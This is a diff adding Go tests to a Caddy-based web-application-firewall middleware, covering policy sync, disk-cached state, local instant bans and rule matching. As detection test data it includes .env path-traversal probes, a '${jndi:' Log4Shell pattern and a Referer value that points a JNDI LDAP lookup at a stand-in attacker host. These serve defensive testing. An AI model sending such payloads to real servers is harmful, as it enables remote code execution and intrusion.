@@ -138,6 +138,23 @@ func TestDoubleEncodedTraversalAndExcludeHosts(t *testing.T) {
 		t.Fatalf("expected rule_env_probe on /foo/../.env, got ok=%v id=%q", ok, rule.ID)
 	}
 
+	// Windows-style backslash traversal collapses via cleanURLPath
+	reqBackslash := httptest.NewRequest(http.MethodGet, "https://app.example.com/placeholder", nil)
+	reqBackslash.URL.Path = `/foo\..\.env`
+	reqBackslash.URL.RawPath = `/foo\..\.env`
+	rule, ok = state.MatchURLRule(reqBackslash)
+	if !ok || rule.ID != "rule_env_probe" {
+		t.Fatalf("expected rule_env_probe on backslash traversal, got ok=%v id=%q", ok, rule.ID)
+	}
+
+	// IPv6 host normalization strips brackets and optional port
+	if got := normalizeHost("[::1]:8443"); got != "::1" {
+		t.Fatalf("normalizeHost([::1]:8443) = %q, want ::1", got)
+	}
+	if got := normalizeHost("[::1]"); got != "::1" {
+		t.Fatalf("normalizeHost([::1]) = %q, want ::1", got)
+	}
+
 	// Trailing slash preserved for /.git/
 	reqGit := httptest.NewRequest(http.MethodGet, "https://app.example.com/.git/config", nil)
 	rule, ok = state.MatchURLRule(reqGit)
@@ -454,5 +471,373 @@ func TestEnrollSyncRotateAndFailOpen(t *testing.T) {
 	}
 	if rec.Code != http.StatusOK {
 		t.Fatalf("expected fail-open 200 when central unreachable, got %d", rec.Code)
+	}
+}
+
+func TestStatusRecorderIgnoresInformational1xx(t *testing.T) {
+	inner := httptest.NewRecorder()
+	rec := newStatusRecorder(inner)
+	rec.WriteHeader(http.StatusEarlyHints)
+	rec.WriteHeader(http.StatusNotFound)
+	if rec.status != http.StatusNotFound {
+		t.Fatalf("expected final status 404 after 103 Early Hints, got %d", rec.status)
+	}
+}
+
+func TestSyncRestoresDeltasOnServerErrorAndSkipsEventsWhenForbidden(t *testing.T) {
+	var syncStatus atomic.Int32
+	syncStatus.Store(http.StatusServiceUnavailable)
+	var eventCalls atomic.Int32
+
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		switch r.URL.Path {
+		case "/api/v1/sync":
+			w.WriteHeader(int(syncStatus.Load()))
+		case "/api/v1/events":
+			eventCalls.Add(1)
+			w.WriteHeader(http.StatusAccepted)
+		}
+	}))
+	defer srv.Close()
+
+	app := &App{
+		cfg: Config{
+			CentralURL:        srv.URL,
+			NodeName:          "edge-err",
+			AllowInsecureHTTP: true,
+		},
+		httpClient: srv.Client(),
+	}
+	app.setCredentials(&Credentials{CentralURL: srv.URL, NodeID: "nd_1", NodeName: "edge-err", APIKey: "sk_node_x"})
+	app.blockedDelta.Add(3)
+	app.requestsDelta.Add(25)
+
+	code, err := app.syncOnce(context.Background())
+	if err == nil || code != http.StatusServiceUnavailable {
+		t.Fatalf("expected 503 sync error, got code=%d err=%v", code, err)
+	}
+	if app.blockedDelta.Load() != 3 || app.requestsDelta.Load() != 25 {
+		t.Fatalf("expected heartbeat deltas restored after 503, got blocked=%d reqs=%d", app.blockedDelta.Load(), app.requestsDelta.Load())
+	}
+
+	// 403 marks nodeBlocked and suppresses /api/v1/events spam
+	syncStatus.Store(http.StatusForbidden)
+	code, _ = app.syncOnce(context.Background())
+	if code != http.StatusForbidden || !app.nodeBlocked.Load() {
+		t.Fatalf("expected 403 to set nodeBlocked, code=%d blocked=%v", code, app.nodeBlocked.Load())
+	}
+	if err := app.postEvents(context.Background(), []AccessEvent{{IP: "198.51.100.1", Method: "GET", Path: "/"}}); err != nil {
+		t.Fatalf("unexpected error posting while blocked: %v", err)
+	}
+	if eventCalls.Load() != 0 {
+		t.Fatalf("expected 0 /events HTTP calls while nodeBlocked, got %d", eventCalls.Load())
+	}
+
+	// 304 clears nodeBlocked so events resume
+	syncStatus.Store(http.StatusNotModified)
+	code, err = app.syncOnce(context.Background())
+	if err != nil || code != http.StatusNotModified || app.nodeBlocked.Load() {
+		t.Fatalf("expected 304 to clear nodeBlocked, code=%d err=%v blocked=%v", code, err, app.nodeBlocked.Load())
+	}
+	if err := app.postEvents(context.Background(), []AccessEvent{{IP: "198.51.100.1", Method: "GET", Path: "/"}}); err != nil {
+		t.Fatalf("expected events post to succeed after unblocked: %v", err)
+	}
+	if eventCalls.Load() != 1 {
+		t.Fatalf("expected 1 /events HTTP call after unblocked, got %d", eventCalls.Load())
+	}
+}
+
+func TestDiskCachedStateAcrossRestarts(t *testing.T) {
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.URL.Path == "/api/v1/sync" {
+			payload := SyncPayload{
+				ETag: "v9-diskcache",
+				Decisions: DecisionsPayload{
+					IPs: []string{"198.51.100.201"},
+				},
+			}
+			w.Header().Set("Content-Encoding", "gzip")
+			w.Header().Set("Content-Type", "application/json")
+			gz := gzip.NewWriter(w)
+			_ = json.NewEncoder(gz).Encode(payload)
+			_ = gz.Close()
+		}
+	}))
+	defer srv.Close()
+
+	dataDir := t.TempDir()
+	app1 := &App{
+		cfg: Config{
+			CentralURL:        srv.URL,
+			NodeName:          "edge-disk",
+			AllowInsecureHTTP: true,
+		},
+		dataDir:    dataDir,
+		httpClient: srv.Client(),
+	}
+	app1.setCredentials(&Credentials{CentralURL: srv.URL, NodeID: "nd_d", NodeName: "edge-disk", APIKey: "sk_node_d"})
+
+	if code, err := app1.syncOnce(context.Background()); err != nil || code != http.StatusOK {
+		t.Fatalf("initial sync failed: code=%d err=%v", code, err)
+	}
+
+	stateFile := filepath.Join(dataDir, "fairway", "state.json.gz")
+	info, err := os.Stat(stateFile)
+	if err != nil {
+		t.Fatalf("cached state.json.gz missing: %v", err)
+	}
+	if info.Mode().Perm() != 0o600 {
+		t.Fatalf("expected 0600 perms on state.json.gz, got %o", info.Mode().Perm())
+	}
+
+	// Simulate restart while central is unreachable: loadCachedState restores protection immediately
+	app2 := &App{
+		cfg: Config{
+			CentralURL:        "http://127.0.0.1:1",
+			NodeName:          "edge-disk",
+			AllowInsecureHTTP: true,
+		},
+		dataDir: dataDir,
+	}
+	if ok := app2.loadCachedState(); !ok {
+		t.Fatal("expected loadCachedState to restore persisted policy snapshot")
+	}
+	st := app2.state.Load()
+	if st == nil || st.ETag != "v9-diskcache" || !st.IsBanned(netip.MustParseAddr("198.51.100.201")) {
+		t.Fatalf("cached state did not restore ETag and banned IP: %+v", st)
+	}
+}
+
+func TestLocalInstantBanSelfDefense(t *testing.T) {
+	app := &App{
+		cfg: Config{
+			BlockMode:       "plain",
+			BlockStatus:     403,
+			LogStaticAssets: true,
+		},
+		localBans: newLocalBanCache(60 * time.Second),
+		eventsCh:  make(chan AccessEvent, eventQueueCapacity),
+	}
+	app.state.Store(BuildMatcherState(SyncPayload{
+		ETag:      "v1-local",
+		Allowlist: []string{"192.0.2.5/32"},
+		URLRules: []URLRulePayload{
+			{
+				ID:        "rule_env",
+				Target:    "path",
+				MatchType: "prefix",
+				Patterns:  []string{"/.env"},
+				Action:    "instant_ban",
+			},
+			{
+				ID:        "rule_count",
+				Target:    "path",
+				MatchType: "prefix",
+				Patterns:  []string{"/sqli"},
+				Action:    "block_and_count",
+			},
+		},
+	}))
+
+	m := &Middleware{app: app}
+	nextOK := caddyhttp.HandlerFunc(func(w http.ResponseWriter, r *http.Request) error {
+		w.WriteHeader(http.StatusOK)
+		return nil
+	})
+
+	// 1. Hit instant_ban rule -> blocked AND added to localBans
+	rec1 := httptest.NewRecorder()
+	req1 := httptest.NewRequest(http.MethodGet, "https://example.com/.env", nil)
+	req1.RemoteAddr = "198.51.100.88:4444"
+	if err := m.ServeHTTP(rec1, req1, nextOK); err != nil {
+		t.Fatal(err)
+	}
+	if rec1.Code != 403 {
+		t.Fatalf("expected 403 on /.env, got %d", rec1.Code)
+	}
+
+	// 2. Immediate follow-up request to benign path from same IP is blocked locally without waiting for /sync
+	rec2 := httptest.NewRecorder()
+	req2 := httptest.NewRequest(http.MethodGet, "https://example.com/index.html", nil)
+	req2.RemoteAddr = "198.51.100.88:4445"
+	if err := m.ServeHTTP(rec2, req2, nextOK); err != nil {
+		t.Fatal(err)
+	}
+	if rec2.Code != 403 {
+		t.Fatalf("expected local instant self-ban 403 on /index.html, got %d", rec2.Code)
+	}
+
+	// 3. block_and_count rule does NOT trigger local instant self-ban
+	rec3 := httptest.NewRecorder()
+	req3 := httptest.NewRequest(http.MethodGet, "https://example.com/sqli", nil)
+	req3.RemoteAddr = "198.51.100.89:4446"
+	_ = m.ServeHTTP(rec3, req3, nextOK)
+	if rec3.Code != 403 {
+		t.Fatalf("expected 403 on /sqli, got %d", rec3.Code)
+	}
+	rec4 := httptest.NewRecorder()
+	req4 := httptest.NewRequest(http.MethodGet, "https://example.com/index.html", nil)
+	req4.RemoteAddr = "198.51.100.89:4447"
+	_ = m.ServeHTTP(rec4, req4, nextOK)
+	if rec4.Code != 200 {
+		t.Fatalf("block_and_count should not local-ban benign follow-up, got %d", rec4.Code)
+	}
+
+	// 4. Expired local ban clears automatically
+	ip := netip.MustParseAddr("198.51.100.88")
+	if app.localBans.IsBanned(ip, time.Now().Unix()+120) {
+		t.Fatal("expected local ban to expire after TTL")
+	}
+}
+
+func TestStaticAssetTelemetryFilter(t *testing.T) {
+	app := &App{
+		cfg: Config{
+			BlockMode:       "plain",
+			BlockStatus:     403,
+			LogStaticAssets: false,
+		},
+		eventsCh: make(chan AccessEvent, eventQueueCapacity),
+	}
+	m := &Middleware{app: app}
+
+	send := func(urlPath string, status int) {
+		rec := httptest.NewRecorder()
+		req := httptest.NewRequest(http.MethodGet, "https://example.com"+urlPath, nil)
+		req.RemoteAddr = "198.51.100.12:1234"
+		next := caddyhttp.HandlerFunc(func(w http.ResponseWriter, r *http.Request) error {
+			w.WriteHeader(status)
+			return nil
+		})
+		if err := m.ServeHTTP(rec, req, next); err != nil {
+			t.Fatal(err)
+		}
+	}
+
+	send("/assets/app.css", http.StatusOK)       // skipped
+	send("/assets/logo.PNG", http.StatusOK)      // skipped (case-insensitive)
+	send("/assets/missing.css", http.StatusNotFound) // logged (4xx)
+	send("/api/v1/items", http.StatusOK)         // logged (non-static)
+
+	if app.requestsDelta.Load() != 4 {
+		t.Fatalf("expected all 4 requests counted in requestsDelta, got %d", app.requestsDelta.Load())
+	}
+	if len(app.eventsCh) != 2 {
+		t.Fatalf("expected only 2 non-static/4xx events enqueued, got %d", len(app.eventsCh))
+	}
+	ev1 := <-app.eventsCh
+	ev2 := <-app.eventsCh
+	if ev1.Path != "/assets/missing.css" || ev2.Path != "/api/v1/items" {
+		t.Fatalf("unexpected logged paths: %q, %q", ev1.Path, ev2.Path)
+	}
+}
+
+func TestSyncSendsETagAndDroppedEventsHeaders(t *testing.T) {
+	var gotETag, gotDropped string
+	var failFirst atomic.Bool
+	failFirst.Store(true)
+
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.URL.Path == "/api/v1/sync" {
+			gotETag = r.Header.Get("X-Fairway-ETag")
+			gotDropped = r.Header.Get("X-Fairway-Dropped-Events")
+			if failFirst.Swap(false) {
+				w.WriteHeader(http.StatusServiceUnavailable)
+				return
+			}
+			w.WriteHeader(http.StatusNotModified)
+		}
+	}))
+	defer srv.Close()
+
+	app := &App{
+		cfg: Config{
+			CentralURL:        srv.URL,
+			NodeName:          "edge-hdr",
+			AllowInsecureHTTP: true,
+		},
+		httpClient: srv.Client(),
+	}
+	app.setCredentials(&Credentials{CentralURL: srv.URL, NodeID: "nd_h", NodeName: "edge-hdr", APIKey: "sk_node_h"})
+	app.state.Store(BuildMatcherState(SyncPayload{ETag: "v7-abc12345"}))
+	app.droppedEvents.Add(42)
+
+	// First call fails with 503 -> droppedEvents must be restored
+	if code, err := app.syncOnce(context.Background()); err == nil || code != http.StatusServiceUnavailable {
+		t.Fatalf("expected 503, got code=%d err=%v", code, err)
+	}
+	if app.droppedEvents.Load() != 42 {
+		t.Fatalf("expected droppedEvents restored to 42 after 503, got %d", app.droppedEvents.Load())
+	}
+
+	// Second call succeeds with 304 -> headers reported and counter drained
+	if code, err := app.syncOnce(context.Background()); err != nil || code != http.StatusNotModified {
+		t.Fatalf("expected 304, got code=%d err=%v", code, err)
+	}
+	if gotETag != "v7-abc12345" || gotDropped != "42" {
+		t.Fatalf("unexpected sync headers: etag=%q dropped=%q", gotETag, gotDropped)
+	}
+	if app.droppedEvents.Load() != 0 {
+		t.Fatalf("expected droppedEvents drained to 0, got %d", app.droppedEvents.Load())
+	}
+}
+
+func TestURLRuleMethodsWildcardHostsAndHeaderTarget(t *testing.T) {
+	state := BuildMatcherState(SyncPayload{
+		ETag: "v1-scoped-rules",
+		URLRules: []URLRulePayload{
+			{
+				ID:           "rule_wp_post_only",
+				Name:         "WP Login POST Only",
+				Target:       "path",
+				MatchType:    "exact",
+				Patterns:     []string{"/wp-login.php"},
+				Methods:      []string{"POST"},
+				IncludeHosts: []string{"*.blog.example.com", "main.example.com"},
+				ExcludeHosts: []string{"staging.blog.example.com"},
+				Action:       "block_and_count",
+			},
+			{
+				ID:         "rule_hdr_jndi",
+				Name:       "Referer Log4Shell",
+				Target:     "header",
+				HeaderName: "referer",
+				MatchType:  "contains_ci",
+				Patterns:   []string{"${jndi:"},
+				Action:     "instant_ban",
+			},
+		},
+	})
+
+	// 1. GET /wp-login.php on included host -> skipped (method mismatch)
+	reqGet := httptest.NewRequest(http.MethodGet, "https://eu.blog.example.com/wp-login.php", nil)
+	if r, ok := state.MatchURLRule(reqGet); ok {
+		t.Fatalf("expected GET to skip POST-only rule, matched %q", r.ID)
+	}
+
+	// 2. POST /wp-login.php on wildcard included host -> matches
+	reqPostOK := httptest.NewRequest(http.MethodPost, "https://eu.blog.example.com/wp-login.php", nil)
+	if r, ok := state.MatchURLRule(reqPostOK); !ok || r.ID != "rule_wp_post_only" {
+		t.Fatalf("expected rule_wp_post_only on wildcard host, got ok=%v id=%q", ok, r.ID)
+	}
+
+	// 3. POST /wp-login.php on excluded subdomain -> skipped
+	reqExcluded := httptest.NewRequest(http.MethodPost, "https://staging.blog.example.com/wp-login.php", nil)
+	if r, ok := state.MatchURLRule(reqExcluded); ok {
+		t.Fatalf("expected excluded host to skip rule, matched %q", r.ID)
+	}
+
+	// 4. POST /wp-login.php on non-included host (and suffix trap evilblog.example.com) -> skipped
+	reqOther := httptest.NewRequest(http.MethodPost, "https://evilblog.example.com/wp-login.php", nil)
+	if r, ok := state.MatchURLRule(reqOther); ok {
+		t.Fatalf("expected non-matching host to skip rule, matched %q", r.ID)
+	}
+
+	// 5. Header target matches case-insensitive header name and multi-value headers
+	reqHdr := httptest.NewRequest(http.MethodGet, "https://other.example.org/", nil)
+	reqHdr.Header.Add("Referer", "https://benign.example.org/")
+	reqHdr.Header.Add("Referer", "${JNDI:ldap://evil.example/a}")
+	if r, ok := state.MatchURLRule(reqHdr); !ok || r.ID != "rule_hdr_jndi" {
+		t.Fatalf("expected rule_hdr_jndi to match Referer header, got ok=%v id=%q", ok, r.ID)
 	}
 }
